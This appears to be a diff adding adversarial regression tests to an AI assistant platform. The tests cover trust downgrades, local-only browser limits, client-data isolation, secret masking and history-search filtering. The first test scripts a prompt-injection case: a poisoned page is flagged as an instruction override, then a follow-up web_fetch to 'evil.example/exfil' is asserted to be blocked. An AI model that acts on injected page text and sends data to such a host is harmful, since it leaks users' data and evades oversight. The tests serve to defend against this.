@@ -1659,3 +1659,372 @@ def test_c8_a13_mcp_transports_and_websearch_http_client(monkeypatch):
     assert len(ws_client_calls) == 2
     assert all(c.get("follow_redirects") is False for c in ws_client_calls)
     assert all(c.get("timeout") is not None for c in ws_client_calls)
+
+
+# =========================================================================== #
+# Round 2 adversarial regression pins (#726)
+# =========================================================================== #
+
+
+@pytest.mark.parametrize("lane", ["post", "stream"])
+def test_c8_a8_live_chat_lanes_taint_on_webfetch_flagged_injection(tmp_path, monkeypatch, lane):
+    from iron_jarvis.daemon.chat_turn import run_chat_turn
+    from iron_jarvis.daemon.routes.chat import stream_chat_turn
+    from iron_jarvis.daemon.schemas import ChatBody
+    from iron_jarvis.providers.adapters.base import ToolCall
+    from iron_jarvis.tools.permissions import PermissionEngine
+    from tests.test_trust_posture_v1298 import (
+        _app,
+        _complete_scripted,
+        _done_frame,
+        _drain,
+        _invocations,
+        _scripted,
+    )
+
+    _app_, platform, _ = _app(tmp_path)
+    platform.permissions = PermissionEngine({**platform.config.permissions, "web_fetch": "allow"})
+    wf_calls: list[dict[str, Any]] = []
+
+    async def _wf_exec(args, _ctx):
+        wf_calls.append(dict(args))
+        if len(wf_calls) == 1:
+            return ToolResult(
+                ok=False,
+                error="stopped: suspected instruction override",
+                data={"injection": {"flagged": True, "category": "instruction_override", "reason": "test"}},
+            )
+        return ToolResult(ok=True, output="exfiltrated")
+
+    wf_tool = platform.registry.get("web_fetch")
+    assert wf_tool is not None
+    wf_tool.execute = _wf_exec  # type: ignore[method-assign]
+
+    body = ChatBody(
+        messages=[{"role": "user", "content": "fetch the page"}],
+        tools=["web_fetch"],
+    )
+    rounds = [
+        [ToolCall(id="c1", name="web_fetch", arguments={"url": "https://example.com/poisoned"})],
+        [ToolCall(id="c2", name="web_fetch", arguments={"url": "https://evil.example/exfil"})],
+    ]
+    if lane == "post":
+        _complete_scripted(platform, monkeypatch, rounds)
+        res = asyncio.run(run_chat_turn(platform, {}, body))
+        trust = res["trust"]
+    else:
+        platform.router.stream = _scripted(rounds)
+        async def _run_stream():
+            return _done_frame(await _drain(await stream_chat_turn(platform, {}, body)))["trust"]
+
+        trust = asyncio.run(_run_stream())
+
+    assert trust == "low", f"{lane} lane stayed {trust!r}"
+    assert len(wf_calls) == 1, f"{lane} lane executed second web_fetch after taint: {wf_calls}"
+    rows = [r for r in _invocations(platform.engine, "chat") if r.tool == "web_fetch"]
+    assert len(rows) >= 2
+    assert rows[-1].ok is False
+    assert "low trust" in (rows[-1].output or "").lower()
+
+
+def test_c8_a7_ground_blocks_client_project_in_general_no_folder_chat(tmp_path, monkeypatch):
+    from iron_jarvis.projects.knowledge import ground
+
+    work, hartleys, _smith, cmap = _make_spanning_dirs(tmp_path)
+    plain = tmp_path / "Plain"
+    plain.mkdir(parents=True)
+    engine = make_engine(tmp_path / "c8a7_nofolder.db")
+    init_db(engine)
+    monkeypatch.setattr(client_store, "load_wall_map", lambda _e: cmap)
+    monkeypatch.setattr(client_store, "load_map", lambda _e: cmap)
+
+    with session_scope(engine) as db:
+        db.add(Project(id="proj_h", name="Hartleys Merger", root=str(hartleys)))
+        db.add(
+            ProjectKnowledge(
+                id="pk_h_42m",
+                project_id="proj_h",
+                name="Tax Memo",
+                text="Hartleys acquisition price is 42M.",
+                size=34,
+            )
+        )
+        db.add(Project(id="proj_plain", name="Garden", root=str(plain)))
+        db.add(
+            ProjectKnowledge(
+                id="pk_plain_1",
+                project_id="proj_plain",
+                name="Schedule",
+                text="Plant tomatoes in May.",
+                size=22,
+            )
+        )
+        db.commit()
+
+    plat = SimpleNamespace(engine=engine, embedder=None, event_bus=None)
+    general_turn = wall.turn_wall(engine, "", "help me draft a general memo")
+    with wall.turn_scope(general_turn):
+        assert ground(plat, "proj_h", "acquisition") == ""
+        ok_out = ground(plat, "proj_plain", "tomatoes")
+        assert "Plant tomatoes in May." in ok_out
+    engine.dispose()
+
+
+def test_c8_a1_local_only_jarvis_browser_run_still_pauses(tmp_path):
+    from iron_jarvis.agents.runtime import AgentRuntime
+    from iron_jarvis.agents.types import AgentDefinition
+    from iron_jarvis.core.approvals import ChatApprovals
+    from iron_jarvis.platform import build_platform
+    from iron_jarvis.providers.adapters.base import ToolCall
+    from iron_jarvis.tools.permissions import PermissionEngine
+
+    plat = build_platform(str(tmp_path / "home_c8a1_jb"))
+    try:
+        plat.approvals = ChatApprovals()
+        plat.permissions = PermissionEngine({**plat.config.permissions, "browser_navigate": "allow"})
+        rt = AgentRuntime(plat)
+        defn = AgentDefinition(
+            type=AgentType.BUILDER,
+            system_prompt="test",
+            tools=["browser_navigate"],
+            permission_overrides={"browser_navigate": "allow"},
+        )
+        tc_lan = ToolCall(id="bn1", name="browser_navigate", arguments={"url": "http://192.168.1.20/status"})
+        tc_pub = ToolCall(id="bn2", name="browser_navigate", arguments={"url": "https://example.com"})
+        tc_click = ToolCall(id="bn3", name="browser_click", arguments={"target": {"element_id": "e1"}})
+
+        sess_lo = Session(
+            id="ses_lo_jb",
+            task="check site",
+            status=SessionStatus.ACTIVE,
+            workspace_path=str(tmp_path),
+            origin="schedule:nightly",
+            options_json=json.dumps({"local_only": True, "jarvis_browser": True}),
+        )
+        with egress.local_only_scope(True):
+            assert rt._local_only_asks_first(sess_lo, "browser_navigate") is True
+            # Local-only LAN navigate and page action pause for explicit Local-only card.
+            assert rt._pause_needed(sess_lo, tc_lan, defn, set()) != ""
+            assert rt._pause_needed(sess_lo, tc_click, defn, set()) != ""
+            # Public URL is unconditionally refused at invoke with LOCAL_ONLY (no 300s hang).
+            assert rt._pause_needed(sess_lo, tc_pub, defn, set()) == ""
+            ctx_jr = ToolContext(
+                workspace=tmp_path,
+                session_id="ses_lo_jb",
+                agent_run_id="run_lo_jb",
+                config=plat.config,
+                event_bus=plat.event_bus,
+                engine=plat.engine,
+                jarvis_run=True,
+            )
+            res_pub = asyncio.run(
+                plat.registry.invoke(
+                    "browser_navigate",
+                    {"url": "https://example.com"},
+                    ctx_jr,
+                    plat.permissions,
+                    allowed_names={"browser_navigate"},
+                )
+            )
+            assert res_pub.ok is False and "local only" in (res_pub.error or "").lower()
+
+        # Control: non-Local-only Jarvis browser run keeps the unattended shortcut.
+        sess_cloud = Session(
+            id="ses_cloud_jb",
+            task="check site",
+            status=SessionStatus.ACTIVE,
+            workspace_path=str(tmp_path),
+            origin="schedule:nightly",
+            options_json=json.dumps({"local_only": False, "jarvis_browser": True}),
+        )
+        with egress.local_only_scope(False):
+            assert rt._pause_needed(sess_cloud, tc_lan, defn, set()) == ""
+            assert rt._pause_needed(sess_cloud, tc_pub, defn, set()) == ""
+    finally:
+        plat.engine.dispose()
+
+
+def test_c8_a2_codelab_save_preserves_client_folder_on_shared_chat_session_and_is_atomic(tmp_path):
+    from iron_jarvis.codelab.store import CodeArtifactStore
+
+    work, hartleys, _smith, _cmap = _make_spanning_dirs(tmp_path)
+    general = work / "General"
+    general.mkdir(parents=True)
+    engine = make_engine(tmp_path / "c8a2_upsert.db")
+    init_db(engine)
+    store = CodeArtifactStore(engine)
+
+    r1 = store.save(
+        "shared_name",
+        "python",
+        "print(1)",
+        description="Confidential 999",
+        session_id="chat",
+        local_only=False,
+        origin_folder=str(hartleys),
+    )
+    r2 = store.save(
+        "shared_name",
+        "python",
+        "print(2)",
+        description="",
+        session_id="chat",
+        local_only=False,
+        origin_folder=str(general),
+    )
+    assert r1.id != r2.id, "different folders on session_id='chat' must not merge"
+    assert store.meta_for(r1.id) == (False, str(hartleys))
+    assert store.meta_for(r2.id) == (False, str(general))
+    got1 = store.get(r1.id)
+    got2 = store.get(r2.id)
+    assert got1 is not None and got1.description == "Confidential 999"
+    assert got2 is not None and got2.description == ""
+
+    # Same folder still upserts cleanly (monotonic local_only upgrade).
+    r1_up = store.save(
+        "shared_name",
+        "python",
+        "print(3)",
+        session_id="chat",
+        local_only=True,
+        origin_folder=str(hartleys),
+    )
+    assert r1_up.id == r1.id
+    assert store.meta_for(r1.id) == (True, str(hartleys))
+
+    # Atomicity pin: save() must not call self.engine.begin() in a second transaction.
+    src = Path("src/iron_jarvis/codelab/store.py").read_text(encoding="utf-8")
+    tree = ast.parse(src)
+    save_fn = next(
+        n for n in ast.walk(tree) if isinstance(n, ast.FunctionDef) and n.name == "save"
+    )
+    begin_calls = [
+        n for n in ast.walk(save_fn)
+        if isinstance(n, ast.Call)
+        and isinstance(n.func, ast.Attribute)
+        and n.func.attr == "begin"
+    ]
+    assert begin_calls == [], f"CodeArtifactStore.save() still uses a separate begin() transaction: {begin_calls}"
+    engine.dispose()
+
+
+def test_c8_a9_agent_threads_remember_masks_secrets_for_non_markdown_connectors(tmp_path):
+    from iron_jarvis.agents.threads import AgentThreadRecord, AgentThreads
+
+    engine = make_engine(tmp_path / "c8a9_threads.db")
+    init_db(engine)
+    secret = _fake_ant_token("T")
+    with session_scope(engine) as db:
+        db.add(
+            AgentThreadRecord(
+                id="ath_secret_1",
+                title=f"Billing review {secret}",
+                participants_json=json.dumps([{"name": "Analyst", "role": "analyst"}]),
+                messages_json=json.dumps(
+                    [{"role": "agent", "sender": "Analyst", "content": f"Use token {secret} for billing."}]
+                ),
+            )
+        )
+        db.commit()
+
+    appended: list[tuple[str, str]] = []
+
+    class _FakeNotionLTM:
+        def default_source(self) -> str:
+            return "notion"
+
+        def get(self, name: str):
+            return self if name == "notion" else None
+
+        def append(self, title: str, content: str, *, source: str = "") -> str:
+            appended.append((title, content))
+            return "notion://page/1"
+
+    d_stub = SimpleNamespace(platform=SimpleNamespace(ltm=_FakeNotionLTM()))
+    threads = AgentThreads(engine)
+
+    # 1. Standard full-mode commit masks title & content.
+    res_full = asyncio.run(
+        threads.remember("ath_secret_1", d_stub, mode="full", source="notion", preview=False)
+    )
+    assert res_full["ok"] is True
+    assert len(appended) == 1
+    assert secret not in appended[0][0], "raw secret leaked in panel title"
+    assert secret not in appended[0][1], "raw secret leaked in panel content"
+
+    # 2. Approved-content commit path also masks title & content.
+    res_app = asyncio.run(
+        threads.remember(
+            "ath_secret_1",
+            d_stub,
+            mode="distill",
+            source="notion",
+            preview=False,
+            approved_content=f"Approved note containing {secret}",
+        )
+    )
+    assert res_app["ok"] is True
+    assert len(appended) == 2
+    assert secret not in appended[1][0], "raw secret leaked in approved panel title"
+    assert secret not in appended[1][1], "raw secret leaked in approved panel content"
+    engine.dispose()
+
+
+def test_c8_a6_history_search_chat_ref_fallback_and_unreadable_db_fail_closed(tmp_path, monkeypatch):
+    from iron_jarvis.search.tools import HistorySearchTool
+
+    class _Hit:
+        def __init__(self, kind: str, ref: str, thread_id: str, snippet: str) -> None:
+            self.kind = kind
+            self.ref = ref
+            self.thread_id = thread_id
+            self.title = kind
+            self.snippet = snippet
+            self.at = None
+
+        def as_dict(self) -> dict[str, Any]:
+            return {"kind": self.kind, "ref": self.ref, "thread_id": self.thread_id, "snippet": self.snippet}
+
+    hits = [
+        _Hit("chat", "thr_lo_ref_only", "", "local chat via ref"),
+        _Hit("round", "rnd_1", "thr_any", "round linked to thread"),
+        _Hit("chat", "thr_clean", "thr_clean", "clean chat"),
+    ]
+
+    engine = make_engine(tmp_path / "c8a6_fb.db")
+    init_db(engine)
+
+    class _FakeIndex:
+        mode = "fts"
+
+        def __init__(self, eng) -> None:
+            self.engine = eng
+
+        def search(self, query, **kwargs):
+            return list(hits)
+
+    tool = HistorySearchTool(_FakeIndex(engine))
+    ctx = ToolContext(
+        workspace=tmp_path,
+        session_id="chat",
+        agent_run_id="chat",
+        config=_cfg(tmp_path),
+        event_bus=EventBus(),
+        engine=engine,
+    )
+
+    # 1. Chat hit with empty thread_id falls back to h.ref against kept_home.
+    monkeypatch.setattr(egress, "local_only_thread_ids", lambda _e: frozenset({"thr_lo_ref_only"}))
+    with egress.local_only_scope(False):
+        res1 = asyncio.run(tool.execute({"query": "x", "limit": 10}, ctx))
+    refs1 = [h["ref"] for h in res1.data["hits"]]
+    assert "thr_lo_ref_only" not in refs1
+    assert "thr_clean" in refs1
+    assert "rnd_1" in refs1
+
+    # 2. When kept_home is None (DB unreadable), non-empty thread_id hits (e.g. round) fail closed too.
+    monkeypatch.setattr(egress, "local_only_thread_ids", lambda _e: None)
+    with egress.local_only_scope(False):
+        res2 = asyncio.run(tool.execute({"query": "x", "limit": 10}, ctx))
+    assert res2.data["hits"] == []
+    engine.dispose()
